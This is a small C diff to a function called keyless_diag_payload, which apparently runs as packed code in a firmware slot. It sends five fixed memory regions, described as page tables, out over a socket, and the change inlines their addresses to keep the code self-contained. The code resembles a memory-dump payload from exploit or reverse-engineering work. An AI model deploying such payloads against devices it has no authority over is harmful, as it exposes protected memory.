@@ -68,17 +68,19 @@ __attribute__((noinline)) uint32_t keyless_diag_payload(void) {
         }
     }
 
-    const uint32_t tables[5] = {
-        0x0009F400u, 0x0009EC00u, 0x0009E000u, 0x0009E400u, 0x0009E800u
-    };
     uint32_t header[4];
     header[0] = DIAG_MAGIC;
     header[1] = 1280u; /* five L2 tables x 256 entries */
     header[2] = 1u;
     header[3] = 0u;
     (void)XT4_SOCK_SEND_ALL(fd, header, sizeof(header));
-    for (uint32_t i = 0u; i < 5u; ++i)
-        (void)XT4_SOCK_SEND_ALL(fd, (const void *)(uintptr_t)tables[i], 256u * 4u);
+    /* Send each table with an immediate address.  A const array would be
+     * placed in .rodata outside the packed Slot B .text image. */
+    (void)XT4_SOCK_SEND_ALL(fd, (const void *)(uintptr_t)0x0009F400u, 1024u);
+    (void)XT4_SOCK_SEND_ALL(fd, (const void *)(uintptr_t)0x0009EC00u, 1024u);
+    (void)XT4_SOCK_SEND_ALL(fd, (const void *)(uintptr_t)0x0009E000u, 1024u);
+    (void)XT4_SOCK_SEND_ALL(fd, (const void *)(uintptr_t)0x0009E400u, 1024u);
+    (void)XT4_SOCK_SEND_ALL(fd, (const void *)(uintptr_t)0x0009E800u, 1024u);
     (void)XT4_SOCK_CLOSE(fd);
     return 0xB00700DDu;
 }
